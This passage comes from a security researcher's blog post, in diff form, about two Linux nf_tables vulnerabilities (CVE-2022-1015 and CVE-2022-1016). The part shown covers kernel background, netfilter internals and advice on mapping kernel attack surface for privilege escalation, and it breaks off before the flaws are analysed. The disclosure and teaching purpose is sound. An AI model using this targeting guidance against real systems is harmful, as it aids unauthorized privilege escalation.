@@ -1,0 +1,1491 @@
+# How The Tables Have Turned: An analysis of two new Linux vulnerabilities in nf_tables
+
+02 Apr 2022
+
+Hey there! This post will be about two vulnerabilties I found in the `nf_tables` component of the netfilter subsystem in the Linux kernel.
+
+- CVE-2022-1015 pertains to an out-of-bounds access due to insufficient validation of input arguments, and can lead to arbitrary code execution and local privilege escalation by extension.
+- CVE-2022-1016 pertains to related insufficient stack variable initialization, which can be used to leak a large variety of kernel data to userspace.
+
+These issues should be exploitable on default configurations of the latest Ubuntu and RHEL. I wrote my CVE-2022-1015 PoC targeting Arch Linux, kernel version 5.16-rc3.
+
+You can find the original oss-security report [here](https://www.openwall.com/lists/oss-security/2022/03/28/5). There has been substantial discussion regarding the report on [Hackernews](https://news.ycombinator.com/item?id=30838037) and [Reddit](https://www.reddit.com/r/Linux/comments/tqr7en/osssecurity_Linux_kernel_cve20221015cve20221016/).
+
+This post is geared towards people with at least an elementary understanding of the Linux kernel in terms of functionality and security. I’ve put a considerable amount of effort into making this post accessible for people that are not too familiar with the Linux networking stack; We’re diving deep!
+
+I ended up writing a lot more words than initially anticipated, so here’s a reading guide:
+
+- If you are just here for the vulnz, start at [Section 4](#4-cve-2022-1015)
+- If you also want some background on respective kernel subsystems, start at [Section 2](#2-introduction-to-netfilter)
+- If you’re interested in additional background, read the whole thing.
+
+Hope you enjoy, and let’s jump right in!
+
+------------------------------------------------------------------------
+
+------------------------------------------------------------------------
+
+## 1. Background
+
+In the middle of February, Google’s vulnerability research program announced that they [would continue their kCTF vulnerability reward program](https://security.googleblog.com/2022/02/roses-are-red-violets-are-blue-giving.html), offering bounties ranging from $31,337 to $91,337 for a Linux kernel exploit that can escalate an unprivileged process to root privileges from a [nsjail](https://github.com/google/nsjail) sandbox.
+
+Being a poor student, this of course caught my eye. This was my first time doing “real-world” vulnerability research, but in my adventures playing CTF with [organizers](https://ctftime.org/team/42934/), I’ve become approximately familiar with Linux kernel security. After many hours of little to no progress (but a substantial increase in Linux knowledge), I managed to find some funny vulnerabilities in the `nf_tables` module.
+
+Sadly, at the end of the day, it turned out that the module is not present on Google’s kCTF instance, so I couldn’t exploit it. Of course, I still reported the bugs, and wrote an LPE exploit for CVE-2022-1015.
+
+------------------------------------------------------------------------
+
+### 1.1. Target identification and auditing strategy
+
+Okay, so you’ve decided you’re going to find some vulnerabilities in Linux. What now? Linux is a gigantic project, and it’s easy to not see the wood for the trees. To make matters worse, many internals are undocumented and require reading a lot of code to understand.
+
+I started by trying to get a detailed view of Linux’ security model. Finding a bug is one thing, but finding a *good* bug is another. After all, not all bugs are created equal:
+
+- If a bug requires root privileges, there is no meaningful security boundary (unless module signing is enabled).
+  - Things that come to mind are most of the (virtual) filesystem modules. Only the initial root user can mount these. The exception lies with vfs’es that specify `FS_USERNS_MOUNT`, in which case you can mount them in a [user namespace](https://man7.org/linux/man-pages/man7/user_namespaces.7.html).
+- If a bug is not accessible through system calls, it probably won’t be exploitable.
+  - This applies to most hardware drivers, since you do not have physical access to the machine. Low level network drivers might still be a good target if you can e.g. send data over bluetooth or 802.11ac.
+  - This of course depends on your exploitation scenario.
+- Many bugs require `CAP_SYS_ADMIN` or `CAP_NET_ADMIN`.
+  - User namespaces are enabled by default, so generally this is not a problem.
+  - Otherwise you will have to escalate privileges to the namespace root inside a container first.
+- Not all modules are present on your target.
+  - Linux is an exceptionally configurable piece of software, and as such configurations vary wildly.
+  - The kernel config is generally accessible from `/proc/config.gz`. Modules can be either loaded in (=m) or compiled separately and loaded at runtime (=y).
+  - You can use `/proc/modules` and `/proc/kallsyms`, but they are not entirely reliable, since modules can be loaded dynamically in the kernel (e.g. `request_module`).
+  - If you are uncertain, write a small program that tries to interact with the module.
+
+These constraints help us to bound the subsystems in which to look for vulnerabilities. I think it’s a good idea to spend some serious time trying to map out attack surface for your particular target.
+
+I’ve definitely learned my lesson regarding the last point. Like mentioned, the `nf_tables` module ended up not being loaded on the kCTF instance. I could have found this out from the beginning and saved myself some disappointment :p. On the other hand, you probably wouldn’t be reading this blog post right now if I did that, so I guess it turned out alright in the end.
+
+A likely explanation for COS, [Google’s container-optimized Linux fork](https://cloud.google.com/container-optimized-os/docs/concepts/features-and-benefits), not shipping with `nf_tables` can be found [here](https://github.com/kubernetes/kubernetes/issues/45385) and [here](https://github.com/kubernetes/kubernetes/issues/96018).
+
+------------------------------------------------------------------------
+
+### 1.2. nf_tables: why?
+
+After evaluating some of the aforementioned points, I decided that my best course of action would probably be to look at networking code. Most of the interesting functionality in there requires `CAP_NET_ADMIN`, but as mentioned, this is not really a problem. On the contrary, I suspect that components that require special capabilities are generally less safe, as kernel developers might have a false sense of security.
+
+I also made a conscious effort to pick a subsystem that I wanted to know more about; this way, even if you don’t find any bugs, you still learn a lot of interesting stuff.
+
+I looked at a bunch of other network subsystems, but didn’t find anything of significance. After casually browsing the `net/` subdirectory, I stumbled upon the `nf_tables` module. It seemed like it was quite complex, and decided to spend some time seeing what this thing was all about.
+
+More importantly, I saw some very amusing terminological coincidences with the cryptocurrency insanity that’s been surfacing recently:
+
+![](https://blog.dbouman.nl/assets/nf_tables_vulns/cryptocurrency_is_a_scam_by_the_way.png)
+
+*NFTs on the Ethereum chain have been lurking in your kernel for ages...👁️👁️*
+
+------------------------------------------------------------------------
+
+## 2. Introduction to netfilter
+
+Netfilter (`net/netfilter`) is a large networking subsystem in the kernel. Essentialy, it places *hooks* all throughout the regular networking modules that other modules can register handlers for. When a hook is reached, control is delegated to these handlers, and they can operate on the respective network packet structure. The handlers can accept, drop, or modify the packets.
+
+These hooks are used as abstract building blocks for higher-level functionality, like [Network Address Translation](https://en.wikipedia.org/wiki/Network_address_translation) and packet filtering.
+
+![](https://arthurchiao.art/assets/img/conntrack/netfilter-design.png)
+
+**High-level netfilter architecture (source: arthurchiao.art)**
+
+Netfilter comes with a bunch of default components that use these hooks. Some examples:
+
+- `nf_conntrack` keeps track of all network connections.
+  - Operates on a higher granularity than packets, grouping packets together in connections.
+  - A connection is not necessarily a transport layer level connection. For example, ICMP also has connection entries.
+  - Collects data for such connections in a database, e.g. amount of packets and bytes sent, creation time, connection state, etc.
+- `nf_nat` performs network address (and port) translation for incoming and outgoing IP packets.
+  - Builds on `nf_conntrack`.
+  - Alters egress packets their source address and port before forwarding them
+  - Alters ingress packets their destination address and port to the host address of the local network host and forwards them accordingly.
+- `nf_queue` delegates packets to usermode, after which a daemon can perform arbitrarily complex tasks on them.
+  - Provides an easy way to extend netfilter in any way you like, at a performance cost.
+- `nf_tables` filters or reroutes packets based on user-defined rules.
+  - Being the successor to iptables, `nf_tables` is protocol-agnostic by design.
+  - Protocol detection logic has to be encoded in the rules.
+  - More on `nf_tables` later! I will explain this component in-depth in section 3, as this post ultimately revolves around it.
+
+To phrase it in simple terms, netfilter provides ways to:
+
+- Implement (stateful) firewalls
+- Implement load balancers
+- Implement network address translation
+- Provide userspace connection logging (à la `ss`, `lsof`, `conntrack`)
+- .. and more!
+
+Of course this is a very simplified explanation, but I hope it helps to give you a general idea of what netfilter is and does. For more detailed resources, see [this blogpost on netfilter/iptables](https://www.digitalocean.com/community/tutorials/a-deep-dive-into-iptables-and-netfilter-architecture) and [this blogpost on nf_conntrack](https://arthurchiao.art/blog/conntrack-design-and-implementation/).
+
+![](https://upload.wikimedia.org/wikipedia/commons/thumb/d/dd/Netfilter-components.svg/2560px-Netfilter-components.svg.png)
+
+*Netfilter components (source: Jan Engelhardt)*
+
+**N.B.** The meta seems to be moving to eBPF based network filtering (see [cilium](https://cilium.io/)). eBPF is also a notorious attack surface, and this is a complex task, so it might be fruitful to investigate security implications of this paradigm shift.
+
+------------------------------------------------------------------------
+
+## 3. Introduction to nf_tables
+
+As mentioned, `nf_tables` exposes an interface to supply rules. These rules will then be “ran” on certain specified packets, after which some sort of verdict is reached to decide whether to drop or allow the packets, or even to reroute them. To get a good understanding of how this works, some more detailed information might be useful.
+
+**N.B.** Generally, `nf_tables` refers to the internal kernel implementation, and nftables refers to `nf_tables` plus all the usermode tools you need to actually use it.
+
+------------------------------------------------------------------------
+
+### 3.1. General nf_tables architecture
+
+In `nf_tables`, a *table* (`struct nft_table`) is a container that’s associated with a specific type network protocol (e.g. `ip, ip6, arp`). Handlers are installed at the respective netfilter hook locations, and whenever a packets hits the route, processing of the respective table begins.
+
+The table is a container that can house a set of *chains* (`struct nft_chain`). In particular, you can add *base chains* to a table, which contain some information regarding what type of traffic they’d like to process. For example, a base chain can specify that it wants to act on ingoing or outgoing traffic, and optionally it can specify that this should only be done for a particular network interface (e.g. the loopback interface or the ethernet interface).
+
+Base chains have a priority attached to them which determines the order in which they are ran. You can also add a regular (non-“base”) chain to a table, but it won’t process any packets automatically (more on this later.)
+
+Lastly, a base chain includes a policy, which determines whether to drop or accept a packet if no clear verdict is reached by the instructions in the chain.
+
+Moving on, the chains are containers for an ordered set of *rules* (`struct nft_rule`). Rules are actions that can be configured inside a chain, and when the chain is evaluated, it will run every one of its rules in sequence. The rules are yet another container for *expressions* (`struct nft_expr`)! The expressions are in turn iterated over and executed, performing actual operations; they’re the instructions for the state machine.
+
+![Trulli](https://blog.dbouman.nl/assets/nf_tables_vulns/nf_tables_analogy.jpg)
+
+*An intuitive nf_tables analogy using the experiental designs of Alfred (alfred.com.au)*
+
+Tables, chains, and rules seem to be first class objects in nftables, but expressions are not. As such, any conventional way to configure nftables abstracts away the latter.
+
+The precise semantics of the state machine will be covered in the next subsection.
+
+The expressions are by far the most interesting part of the whole thing, because they concretely do stuff, and there’s a lot of them. For that reason, let’s take a closer look:
+
+``` c
+/* NOTE: taken from include/net/netfilter/nf_tables.h */
+
+/**
+ *	struct nft_expr_ops - nf_tables expression operations
+ *
+ *	@eval: Expression evaluation function
+ *	@size: full expression size, including private data size
+ *	@init: initialization function
+ *	@activate: activate expression in the next generation
+ *	@deactivate: deactivate expression in next generation
+ *	@destroy: destruction function, called after synchronize_rcu
+ *	@dump: function to dump parameters
+ *	@type: expression type
+ *	@validate: validate expression, called during loop detection
+ *	@data: extra data to attach to this expression operation
+ */
+struct nft_expr_ops {
+	void	(*eval)(const struct nft_expr *expr,    
+		        struct nft_regs *regs,
+			const struct nft_pktinfo *pkt);
+        ...
+        unsigned int			size;
+        ...
+	int	(*init)(const struct nft_ctx *ctx,
+			const struct nft_expr *expr,
+			const struct nlattr * const tb[]);
+        ...
+};
+/**
+ *	struct nft_expr - nf_tables expression
+ *
+ *	@ops: expression ops
+ *	@data: expression private data
+ */
+struct nft_expr {
+	const struct nft_expr_ops	*ops;
+	unsigned char			data[]
+		__attribute__((aligned(__alignof__(u64))));
+};
+```
+
+A `struct nft_expr` acts as an abstract type, and other modules can define concrete implementations by assigning to the `ops` fields. `ops->length` is then used to denote the length of their true size (`sizeof(struct nft_expr_ops) + sizeof(<struct expr_data>)`).
+
+For example, the `immediate` expression (one of the simpler expressions) aliases the data field to
+
+``` c
+struct nft_immediate_expr {
+	struct nft_data  data;
+	u8               dreg;  /* destination register index */
+	u8               dlen;  /* length of destination */
+};
+```
+
+and sets the `ops` field to a pointer to
+
+``` c
+static const struct nft_expr_ops nft_imm_ops = {
+	.type		= &nft_imm_type,
+	.size		= NFT_EXPR_SIZE(sizeof(struct nft_immediate_expr)),
+	.eval		= nft_immediate_eval,
+	.init		= nft_immediate_init,
+	.activate	= nft_immediate_activate,
+	.deactivate	= nft_immediate_deactivate,
+	.destroy	= nft_immediate_destroy,
+	.dump		= nft_immediate_dump,
+	.validate	= nft_immediate_validate,
+	.offload	= nft_immediate_offload,
+	.offload_flags	= NFT_OFFLOAD_F_ACTION,
+};
+```
+
+The expression is then allocated as follows:
+
+``` c
+kzalloc(expr_info.ops->size, GFP_KERNEL);
+```
+
+When actually “running” the expression, the `ops->eval` field is called with some arguemnts, namely the `struct nft_expr` itself (to access its static data, like parameters), a pointer to the memory it can read from and write to (registers, `struct nft_regs`) and some packet info. The new register state is then passed on to the next expression, etc.
+
+The `struct nft_regs` structure also contains a `verdict` field that can be set by an expression to determine control flow.
+
+------------------------------------------------------------------------
+
+### 3.2. The nf_tables state machine in detail
+
+To reason about this architecture, it’s a good idea to look at the actual fetch-execute loop of the state machine machine more closely. `nft_do_chain` is initiated for every distinct base chain in the table. I simplified some parts for brevity, and heavily commented it:
+
+``` c
+/* NOTE: taken from net/netfilter/nf_tables_core.c */
+
+unsigned int
+nft_do_chain(struct nft_pktinfo *pkt, void *priv)
+{
+    const struct nft_chain *chain = priv, *basechain = chain;
+    const struct net *net = nft_net(pkt);
+    struct nft_rule *const *rules;
+    const struct nft_rule *rule;
+    const struct nft_expr *expr, *last;
+    struct nft_regs regs;
+    unsigned int stackptr = 0;
+    struct nft_jumpstack jumpstack[NFT_JUMP_STACK_SIZE];
+    ...
+next_rule:
+    rule = *rules;
+    regs.verdict.code = NFT_CONTINUE;
+    
+    /* Iterate over the rules in the chain */
+    for (; *rules ; rules++) {
+		rule = *rules;
+        
+        /* Iterate over the expressions in the rule, evaluating them */
+        nft_rule_for_each_expr(expr, last, rule) {
+            expr_call_ops_eval(expr, &regs, pkt);
+            
+            /* If no explicit verdict is set, 
+             * continue iterating the rule's expressions*/ 
+            if (regs.verdict.code != NFT_CONTINUE)
+                break;
+        }
+
+        /* If the verdict is NFT_BREAK, 
+         * stop executing this rule and advance to the next rule */
+        if (regs.verdict.code == NFT_BREAK) {
+            regs.verdict.code = NFT_CONTINUE;
+            continue;
+        }
+        /* Else, we stop executing the chain's rules altogether 
+         * and inspect the verdict more closely. */
+        break;
+    }
+    
+    /* Check verdict after the chain has been processed */
+    switch (regs.verdict.code & NF_VERDICT_MASK) {
+    /* If the verdict is any of these, 
+     * stop executing and let the caller 
+     * interpret the given verdict. */ 
+    case NF_ACCEPT: /* Accept the packet, resume any further chain execution */
+    case NF_DROP:   /* Drop the packet */
+    case NF_QUEUE:  /* Delegate packet to usermode program */
+    case NF_STOLEN: /* Drop, but don't clean up conntrack and stuff */
+        return regs.verdict.code;
+    }
+
+    switch (regs.verdict.code) {
+    /* NFT_JUMP is analogous to "calling" another chain.
+     * The return "address" is pushed onto the stack,
+     * and if the chain we go to does not issue
+     * an explicit verdict as seen above, resume
+     * execution from where we left off. */
+    case NFT_JUMP:
+        if (WARN_ON_ONCE(stackptr >= NFT_JUMP_STACK_SIZE))
+            return NF_DROP;
+        jumpstack[stackptr].chain = chain;
+        jumpstack[stackptr].rules = rules + 1;
+        stackptr++;
+        fallthrough;
+    /* NFT_GOTO is analogous to "jumping" to another chain,
+     * i.e. executing another chain without ever returning.
+     * Great naming, i know.. */
+    case NFT_GOTO:
+		chain = regs.verdict.chain;
+		goto do_chain;
+    case NFT_CONTINUE: /* Reached whenever the chain is executed fully
+                        * without an explicit verdict */
+    case NFT_RETURN:   /* Reached whenever issued explicitly 
+                        * to return early from a chain */
+		break;
+    default:
+	    WARN_ON(1);
+    }
+    
+    /* Return to previous chain on call stack if applicable */
+    if (stackptr > 0) {
+	    stackptr--;
+	    chain = jumpstack[stackptr].chain;
+	    rules = jumpstack[stackptr].rules;
+	    goto next_rule;
+    }
+    
+    /* Return the chain's policy (default accept or drop) 
+     * if no clear verdict is reached */
+    return nft_base_chain(basechain)->policy;
+}
+```
+
+This should clear up any confusion about the difference between a chain and a rule. Simply put, the chain can be thought of as a function to which execution can be delegated to. The rules are groups of instructions inside of such a “function” that cannot be jumped to directly, but expressions inside that rule can delegate execution to either
+
+- The next expression (`NFT_CONTINUE`, default)
+- The next rule (`NFT_BREAK`)
+- A jump target (chain) (`NFT_JUMP`, `NFT_GOTO`)
+- The base chain caller (`NF_ACCEPT` etc.)
+
+This also reveals the utility of non-base chains as jump targets. In fact, **only** non-base chains can be jumped to.
+
+------------------------------------------------------------------------
+
+### 3.3. nf_tables expressions
+
+Alright, now that we got that down, let’s quickly review how the expressions work, and how the user can configure them.
+
+Remember that `struct nft_regs` structure that the expressions can read from and write to?
+
+``` c
+/**
+ *	struct nft_regs - nf_tables register set
+ *
+ *	@data: data registers
+ *	@verdict: verdict register
+ *
+ *	The first four data registers alias to the verdict register.
+ */
+struct nft_regs {
+	union {
+		u32			data[20];
+		struct nft_verdict	verdict;
+	};
+};
+-----
+/**
+ * 	struct nft_verdict - nf_tables verdict
+ *
+ * 	@code: nf_tables/netfilter verdict code
+ * 	@chain: destination chain for NFT_JUMP/NFT_GOTO
+ */
+struct nft_verdict {
+	u32				code;
+	struct nft_chain		*chain;
+};
+-----
+/* These are used to index into the registers */
+enum nft_registers {
+	NFT_REG_VERDICT,
+	NFT_REG_1,
+	NFT_REG_2,
+	NFT_REG_3,
+	NFT_REG_4,
+	__NFT_REG_MAX,
+	NFT_REG32_00	= 8,
+	NFT_REG32_01,
+	...
+	NFT_REG32_15,
+};
+
+#define NFT_REG_MAX	(__NFT_REG_MAX - 1)
+#define NFT_REG_SIZE	16
+#define NFT_REG32_SIZE	4
+```
+
+Yeah.. this is actually a bit of a mess. Initially there were 4 registers, each 16 bytes. This was eventually deemed inconvenient, and now you can also index registers at a granularity of four bytes. Also note how the first 16 bytes of the structure actually overlap with the `struct nft_verdict`. The verdict cannot be written to directly, as it contains a `struct nft_chain` pointer for `NFT_{JUMP,GOTO}`, and being able to read from or write to that directly would obviously be problematic. It’s not clear why this is even an union instead of a struct in the first place (does it have any added value?!)
+
+Often times, you can think of these registers (be it the 4-byte or 16-byte ones) as being a sequential buffer instead of discrete registers. Many expressions can read from- or write to multiple sequential registers at once. The users generally provides a source register (a *sreg*) and/or a destination register (a *dreg*) to the expression along with some other parameters, like a length, which are then validated and/or processed before being written to the expression structure. The respective `eval` routine can then use these values.
+
+There’s simply too many expressions to go over all of them, but I’ll make sure to cover any that are relevant to what we’ll be doing later.
+
+![](https://blog.dbouman.nl/assets/nf_tables_vulns/thats_a_lot_of_expressions.png)
+
+*There are quite some expressions*
+
+------------------------------------------------------------------------
+
+#### 3.3.1. nft_immediate_expr
+
+The `nft_immediate_expr` expression (`net/netfilter/nft_immediate.c`) can be used to write some constant data to the registers or to the verdict.
+
+``` c
+struct nft_immediate_expr {
+	struct nft_data  data;  /* nft_data contains up to 16 bytes of data OR a verdict */
+	u8               dreg;  /* destination register index */
+	u8               dlen;  /* length of destination */
+};
+```
+
+The user provides a `dreg` index and up to 16 bytes of immediate `data` that will be written to it, or if `dreg` equals zero, a verdict instead. If the verdict is `NFT_{JUMP,GOTO}` a valid chain identifier also needs to be supplied, which is then resolved to a chain pointer. The `dlen` field is set accordingly.
+
+To my knowledge, the `nft_immediate_expr` expression is the only expression that allows the user to directly write their own arbitrary verdict.
+
+------------------------------------------------------------------------
+
+#### 3.3.2. nft_cmp_expr
+
+The `nft_cmp_expr` expression (`net/netfilter/nft_cmp.c`) can be used to compare register values to some constant data.
+
+``` c
+struct nft_cmp_expr {
+	struct nft_data	data;
+	u8			sreg;
+	u8			len;
+	enum nft_cmp_ops	op:8;
+};
+```
+
+The user provides an `sreg` and up to 16 bytes of `data` (`dlen` is again set accordingly), along with an comparison operation (`NFT_CMP_EQ`, `NFT_CMP_NEQ`, `NFT_CMP_GT`, etc.). Upon evaluation, `dlen` bytes from `sreg` are compared with `data`. If the comparison is false, an `NFT_BREAK` verdict is issued to break from the current rule, and nothing happens if otherwise. This can be used to implement conditional logic inside of a rule.
+
+------------------------------------------------------------------------
+
+#### 3.3.3. nft_bitwise
+
+Moving on to a slightly more complicated case, the `nft_bitwise` expression (`net/netfilter/nft_bitwise.c`) can be used to perform bitwise operations in a variety of ways.
+
+``` c
+struct nft_bitwise {
+    u8                      sreg;
+    u8                      dreg;
+    enum nft_bitwise_ops    op:8;
+    u8                      len;
+    struct nft_data         mask;
+    struct nft_data         xor;
+    struct nft_data         data;
+};
+```
+
+The user provides a `len`, an `sreg` and a `dreg`. An operator (`op`) can be passed to signify the type of bitwise computation to perform:
+
+- If `op` is not set or equals `NFT_BITWISE_BOOL`:
+  - The user supplies up to `len` bytes of `xor` data and/or `mask` data.
+  - `len` is constrained to at most 16.
+  - Upon evaluation, data at `sreg` is XOR’d and masked, result is written at `dreg`.
+- If `op` equals `NFT_BITWISE_LSHIFT` or `NFT_BITWISE_RSHIFT`:
+  - The user supplies a shift amount `data`.
+  - `len` is not constrained beyond bounds checks.
+  - Upon evaluation, the `len` bytes at `sreg` are arithmetically shifted by `data` bits and written at `dreg`.
+    - The shift carry adheres to network byte order if `len` is not a multiple of four.
+
+#### 3.3.4. nft_payload
+
+An interesting expression is `nft_payload`, which can be used to interact with the packet that we are currently operating on as a means of input to the state machine.
+
+``` c
+struct nft_payload {
+	enum nft_payload_bases	base:8;
+	u8			offset;
+	u8			len;
+	u8			dreg;
+};
+```
+
+The user provides a `len`, a `dreg` and an `offset` along with a `base`. The base denotes which protocol layer we are operating on.
+
+| **Base** | **Offsets to** |
+|----|----|
+| `NFT_PAYLOAD_LL_HEADER` | Link layer, e.g. ethernet or 802.11 header |
+| `NFT_PAYLOAD_NETWORK_HEADER` | Network layer, e.g. IPv4 or IPv6 header |
+| `NFT_PAYLOAD_TRANSPORT_HEADER` | Transport layer, e.g. TCP or UDP header |
+| `NFT_PAYLOAD_INNER_HEADER` | Inner header, i.e. the actual packet “contents” |
+
+If the packet in question doesn’t have the requested header, an `NFT_BREAK` verdict is issued.
+
+Otherwise, `len` bytes at `offset` bytes from the chosen base in the packet are written at `dreg`.
+
+#### 3.3.5. nft_meta
+
+Last but not least, we have `nft_meta`, an expression that can either write metadata to the registers, or alter packet metadata itself.
+
+``` c
+struct nft_meta {
+	enum nft_meta_keys	key:8;
+	union {
+		u8		dreg;
+		u8		sreg;
+	};
+};
+```
+
+The user supplies a `key` that refers to a certain metadata type, and a `dreg` at which that metadata is written, or an `sreg` from which data is written to the packet metadata, depending on which the user specified (though not all metadata can be written to.)
+
+There’s too many keys to list, but some interesting ones are:
+
+| **Key** | **Performs** |
+|----|----|
+| `NFT_META_L4PROTO` | Write transport protocol to register, or issue `NFT_BREAK` if the packet doesn’t have one. |
+| `NFT_META_LEN` | Write total packet length to register. |
+| `NFT_META_CPU` | Write CPU on which packet is processed to register. |
+| `NFT_META_PRANDOM` | Write random value to register. |
+| `NFT_META_TIME_{NS,DAY,HOUR}` | Write system time in specified unit to register. |
+| `NFT_META_{I,O}IFKIND` | Write input or output network interface “kind” (identifier) to register. |
+| `NFT_META_PRIORITY` | Either write internal packet priority to register, or write register to internal packet priority. |
+
+------------------------------------------------------------------------
+
+*Subsections 3.4. and 3.5. are not relevant for the vulnerabilities, nor for exploitation. If you’re not interested in extra context, feel free to skip to [Section 4.](#4-cve-2022-1015)*
+
+### 3.4. Communicating with nf_tables through netlink
+
+We’ve got the basics down now, but you might still wonder how you interact with `nf_tables` in the first place!
+
+You can interact with netfilter using *netlink*. Netlink is a kernel interface and protocol that is used to communicate networking information from usermode to kernel and vice versa, and was developed to overcome limitations and pains of plain `ioctl`s. For example, kernel developers using netlink can easily accept variable-length arguments, write shallow validation rules declaratively, et cetera. Almost all Linux network administration utilities use netlink one way or another (for example the `iproute2` stack: `ip`, `ss` and `bridge`.)
+
+You communicate with netlink through an AF_NETLINK socket. Every kernel subsystem that wants to communicate using netlink defines an associated *socket family* that the user has to specify. To create a netlink socket that is hooked up to netfilter, we can use the `NETLINK_NETFILTER` family.
+
+``` c
+int fd = socket(AF_NETLINK, SOCK_DGRAM, NETLINK_NETFILTER);
+```
+
+For a complete list of netlink families, check out `netlink(7)`.
+
+![](https://miro.medium.com/max/1096/1*53yCKJu-eq8Jm6ypqe-i5g.png)
+
+*Basic netlink architecture overview (credit: Kev Jackson)*
+
+One nice little fact about netlink is that it is smart enough to automatically load modules that you request to communicate with, as long as `modprobe` and the module itself are present. The netfilter interface (`nf_netlink.ko`) will also automatically do the same for any components you request (like `nf_tables`). Vulnerability researchers that we are, this means that we don’t have to worry about the modules being loaded beforehand.
+
+`sendmsg` is used to, well, send messages to the netlink socket, with iovecs pointing to `struct nlmsghdr`s, the netlink message headers.
+
+``` c
+struct nlmsghdr {
+	__u32		nlmsg_len;	/* Length of message including header */
+	__u16		nlmsg_type;	/* Message content */
+	__u16		nlmsg_flags;	/* Additional flags */
+	__u32		nlmsg_seq;	/* Sequence number */
+	__u32		nlmsg_pid;	/* Sending process port ID */
+};
+```
+
+In particular, `nlmsg_type` specifies the interface-specific message type we’re sending and `nlmsg_flags` contains some extra information about the type of message this is. `NLM_F_REQUEST` has to be set for every outgoing message, optionally ORed together with one of `NLM_F_CREATE`, `NLM_F_REPLACE`, `NLM_F_APPEND`or `NLM_F_EXCL`. The latter flags are interpreted at discretion of the interface that is handling the message. `nlmsg_len` of course contains the length of the complete message, and `nlmsg_seq` and `nlmsg_pid` specify some information for getting back messages.
+
+The actual message follows right after the header, and contains an interface-specific stucture, optionally followed by a series of *attributes* (`struct nlattr`).
+
+``` c
+struct nlattr {
+	__u16           nla_len;
+	__u16           nla_type;
+};
+```
+
+These attribute headers contain an interface-dependent `nla_type`, and an `nla_len` to denote the total attribute length. After this header, an again interface-dependent structure follows. In the kernel, shallow length and type checks can be performed per attribute declaratively.
+
+To make things more fun, attributes can also contain nested attributes!
+
+You can receive messages from netlink sockets using `recvmsg`, which will write a netlink message of the same format to the specified iovec(s). In order to receive messages, the socket has to `bind` to a `struct sockaddr_nl` with the `AF_NETLINK` family set. Additionally, the *groups* for which you want to receive messages have to be specified.
+
+A netlink interface defines message queue groups that you can subscribe to in order to receive specific messages that interest you. For example, to receive any messages that pertain to `nf_tables` tables you specify the `NFNLGRP_NFTABLES` flag:
+
+``` c
+struct sockaddr_nl rsa = {
+    .nl_family = AF_NETLINK,
+    .nl_groups = 1 << (NFNLGRP_NFTABLES - 1);
+};
+bind(nlfd, (struct sockaddr*)&rsa, sizeof(rsa));
+```
+
+The `NFNLGRP_NFTABLES` group will only be sent messages whenever the `nf_tables` table configuration is altered, but some netlink interfaces also define groups that will be sent messages based on e.g. a network event (one example would be `nf_queue`).
+
+To read more about the netlink protocol, refer to its [RFC](https://datatracker.ietf.org/doc/html/rfc3549) or to [linux/netlink.h](https://elixir.bootlin.com/linux/latest/source/include/linux/netlink.h).
+
+To get an idea of what kinds of requests `nf_tables` can process, all its message types:
+
+``` c
+enum nf_tables_msg_types {
+	NFT_MSG_NEWTABLE,
+	NFT_MSG_GETTABLE,
+	NFT_MSG_DELTABLE,
+	NFT_MSG_NEWCHAIN,
+	NFT_MSG_GETCHAIN,
+	NFT_MSG_DELCHAIN,
+	NFT_MSG_NEWRULE,
+	NFT_MSG_GETRULE,
+	NFT_MSG_DELRULE,
+	NFT_MSG_NEWSET,
+	NFT_MSG_GETSET,
+	NFT_MSG_DELSET,
+	NFT_MSG_NEWSETELEM,
+	NFT_MSG_GETSETELEM,
+	NFT_MSG_DELSETELEM,
+	NFT_MSG_NEWGEN,
+	NFT_MSG_GETGEN,
+	NFT_MSG_TRACE,
+	NFT_MSG_NEWOBJ,
+	NFT_MSG_GETOBJ,
+	NFT_MSG_DELOBJ,
+	NFT_MSG_GETOBJ_RESET,
+	NFT_MSG_NEWFLOWTABLE,
+	NFT_MSG_GETFLOWTABLE,
+	NFT_MSG_DELFLOWTABLE,
+	NFT_MSG_MAX,
+};
+```
+
+------------------------------------------------------------------------
+
+#### 3.4.1. libmnl and libnftnl
+
+If you’re anything like me, you’d be inclined to send (and receive) netlink messages directly through the socket. After embarking upon this dark path, I strongly recommend **not** to do this. The message format truly is a pain to work with directly, and I gave up after an hour or two.
+
+![](https://blog.dbouman.nl/assets/nf_tables_vulns/nietzsche_friedrich_tables.png)
+
+*If you gaze for long into an abyss, the abyss gazes also into you. Or something like that.*
+
+The netfilter maintainers realize this more than anybody, and as a result, libraries have been written to ease the pain. [libmnl](https://git.netfilter.org/libmnl/) manages the message format for us, and [libnftl](https://git.netfilter.org/libnftnl/) builds on it, allowing us to easily abstract away the whole netlink message format.
+
+![](https://blog.dbouman.nl/assets/nf_tables_vulns/thank_you_pablo_from_the_bottom_of_my_heart.png)
+
+*Much better!*
+
+------------------------------------------------------------------------
+
+### 3.5. nft, the nftables usermode command-line utility
+
+`nft` is the usermode component to `nf_tables`. No sane network administrator would ever want to write their rules by manually typing out expressions and their arguments, which is why `nft` processes an easy to use declarative format that can translate abstract logic into concrete rules and expressions. A simple example might provide some insight as to how this logic is compiled:
+
+``` bash
+#!/usr/sbin/nft -f
+
+# Flush the rule set
+flush ruleset
+
+# This table applies to inet, i.e. both ipv4 and ipv6
+table inet example_table {
+    chain example_chain {
+        
+        # This is filter chain (as opposed to a nat or route chain)
+        # It will process any incoming traffic (input)
+        # If no explicit verdict is reached it will accept the packet
+        type filter hook input priority 0; policy accept;
+        
+        # First (and only) rule:
+        # Drop any incoming TCP traffic to port 22
+        tcp dport ssh drop
+    }
+}
+```
+
+Disregarding the table and chain creation, the rule would be compiled to something along the lines of the table below. Keep in mind that the chain’s policy is to accept any packets that do not issue a concrete verdict, so `NFT_BREAK` will implicitly accept.
+
+| **#** | **Expression** | **Arguments** | **Comment** |
+|----|----|----|----|
+| **0** | `nft_meta` | `key=NFT_META_L4PROTO` `dreg=8` | Write transport layer protocol to register 8, or issue `NFT_BREAK` if this packet does have a transport header. |
+| **1** | `nft_cmp_expr` | `op=NFT_CMP_EQ` `sreg=8` `data=IPPROTO_TCP` | Equate the transport layer protocol to `IPPROTO_TCP`, issue`NFT_BREAK` if this results in a mismatch. |
+| **2** | `nft_payload` | `base=NFT_PAYLOAD_TRANSPORT_HEADER` `offset=offsetof(tcphdr, dport)` `len=sizeof_field(tcphdr, dport)` | Write the packet destination port to register 8. |
+| **3** | `nft_cmp_expr` | `op=NFT_CMP_EQ` `sreg=8` `data=22` | Compare destination port to 22, issue `NFT_BREAK` if this results in a mismatch. |
